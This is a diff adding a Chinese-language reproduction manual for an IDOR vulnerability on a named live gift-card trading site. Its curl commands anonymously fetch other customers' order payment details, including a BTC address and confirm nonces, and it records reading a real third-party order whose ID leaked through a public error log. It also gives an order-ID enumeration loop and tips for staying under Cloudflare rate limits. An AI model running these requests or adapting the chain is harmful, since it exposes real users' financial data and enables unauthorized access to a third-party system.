@@ -1,0 +1,73 @@
+# /gift-card-trades/?psm_order=<order_id> 页面级 IDOR 复现手册
+# 原理：页面在 GET ?psm_order=<order_id> 时由服务端内联渲染订单支付弹窗（psm-modal），
+#       但渲染逻辑既不校验登录态也不校验订单归属；同一订单的 admin-ajax 读接口
+#       psm_get_trade_state 有参与方校验 → 页面 GET 是独立于 AJAX 的越权读信道。
+#       2026-11-06 复测：漏洞在当前版本仍成立，且已实证可读真实第三方历史订单。
+
+# ── 前置条件 ────────────────────────────────────────────────
+# 1) 目标存在处于可显示状态的 psm 订单（顺序自增 order_id）；
+#    无需任何账号（匿名即可）。跨账户对照需另备一个非订单参与方的普通 WP 账户。
+# 2) 全程 curl 直连即可，域名前置 Cloudflare，限速 ≥2s，勿并发。
+# 3) 已知可显示订单样本（2026-11-06）：37294（第三方历史单）、48991、49000（自建单）。
+
+# ── Step 1: 匿名读取任意订单支付详情（核心 PoC）──────────────
+curl -s "https://mygiftocash.com/gift-card-trades/?psm_order=48991"
+# 判据：HTTP 200 且 HTML 含完整 psm-modal 弹窗：
+#   <div class="psm-modal">
+#   🎁 Walmart - 97.27 USD              ← 品牌+面额
+#   Order #48991 · Amount: 68.09 USD    ← 成交价
+#   到期时间 + 收款地址（BTC 1Q7uUQQ1PeDoFErAakQuUk2XgnHfjfhrPP）
+#   确认链接 ?psm_order=48991&psm_order_confirm=48991&_wpnonce=1da93263a9
+# （无 Cookie 匿名即可复现）
+
+# ── Step 1b: 第三方真实订单实证（非自建单，2026-11-06 复测）──
+curl -s "https://mygiftocash.com/gift-card-trades/?psm_order=37294"
+# 判据：HTTP/2 200，约 423557B，渲染 "🎁 eBay - 25 USD"、
+#   "Order #37294 · Amount: 21.25 USD" + 收款地址 + 确认链接。
+# order_id 来源：目标公开可读 /error_log 的 PSM_DEBUG 行：
+#   PSM_DEBUG order=37294 original="21.25" stored_price_usd="21.25"（19-May-2026）
+# → 完整攻击链：公开 error_log 泄露历史 order_id → 匿名 IDOR 读取他人订单支付详情。
+
+# ── Step 2: 非参与方账户跨账户读取（对照）────────────────────
+curl -s "https://mygiftocash.com/gift-card-trades/?psm_order=49000" \
+     -H "Cookie: wordpress_logged_in_*=<REDACTED>"   # 账户 B，非该订单参与方
+# 判据：200 渲染 "Walmart - 46.8 USD / Order #49000" 弹窗，_wpnonce=f42c65ead5
+
+# ── Step 3: 对照实验——AJAX 读接口有归属校验（证明页面信道独立绕过）──
+curl -s "https://mygiftocash.com/wp-admin/admin-ajax.php" \
+     -H "Cookie: <账户B会话，REDACTED>" \
+     -d "action=psm_get_trade_state&nonce=b3f91caec1&order_id=49000"
+# 判据：非参与方 B → HTTP 403 {"success":false,"data":"You are not a participant in this trade."}
+#       参与方 A → 200 {"status":"expired",...}
+# 同一订单：AJAX 403 / 页面 GET 200 → 服务端明明有参与方校验、仅页面 GET 渲染漏了，
+# 页面级 IDOR 成立。
+
+# ── Step 4: 顺序 order_id 存在性 oracle ─────────────────────
+for i in 48986 48987 48988 48989 48990 48992 48993 48994 48995 48996 48997 48998 48999 49001 49002 49003 49004 49005; do
+  curl -s "https://mygiftocash.com/gift-card-trades/?psm_order=$i" -o "probe_$i.html"
+  grep -q 'psm-modal' "probe_$i.html" && echo "$i ACTIVE" || echo "$i inactive"
+done
+# 判据：含 psm-modal = 可显示状态的活跃订单；空壳约 402506-403422B = 不可显示。
+# 阴性对照（2026-11-06）：?psm_order=99999999（不存在）与 49102（存在但不可显示）
+#   均 200/~402506B 且无 psm-modal，与空壳同构 → 响应差异由"是否有可显示订单"
+#   决定，与登录态无关。
+# 2026-11-05 顺序枚举 27 个 ID 仅自建单 48991/49000 渲染，未见第三方活跃单；
+# 2026-11-06 经 error_log 定位的第三方历史单 37294 亦可渲染 →
+# 盲枚举枚不到≠漏洞不成立，可显示状态订单密度才是关键，order_id 优先从 error_log 拿。
+
+# ── 额外判据：未登录 confirm nonce 生命周期 ─────────────────
+# 2026-11-05：匿名两次 GET ?psm_order=49000 的 confirm nonce 恒为 fc6848b36f
+#             （同一周期内确定性生成、可复用）。
+# 2026-11-06 复测：?psm_order=48991 的 nonce 已由 1da93263a9 轮换为 bff23f7eaf
+#             → nonce 随 WP nonce 生命周期轮换（约 12-24h），旧值不可跨天复用。
+
+# ── 边界：写路径未验证 ─────────────────────────────────────
+# psm_order_confirm 确认动作是否同样缺归属校验（可致匿名把他人订单改为已付款）
+# 属破坏性写操作，两次验证均按任务约束未触发；需单独立项验证，勿盲目打。
+
+# ── 失败时常见原因 ─────────────────────────────────────────
+# · 页面 200 但无 psm-modal（约 402-403KB 空壳）：该 order_id 处于不可显示状态
+#   （expired/refunded 等，见 49102 案例），不代表漏洞不成立 → 换可显示状态订单
+#   或先跑 Step 4 定位；order_id 可从公开 /error_log 的 PSM_DEBUG 行直接获取
+# · Cloudflare 挑战/重置：降速（≥2s 间隔）、保持单一出口、勿上扫描器
+# · 测试自建单被清理后 order_id 失效：重新经 bp2p/v1 trade/initiate 或业务流建单再测
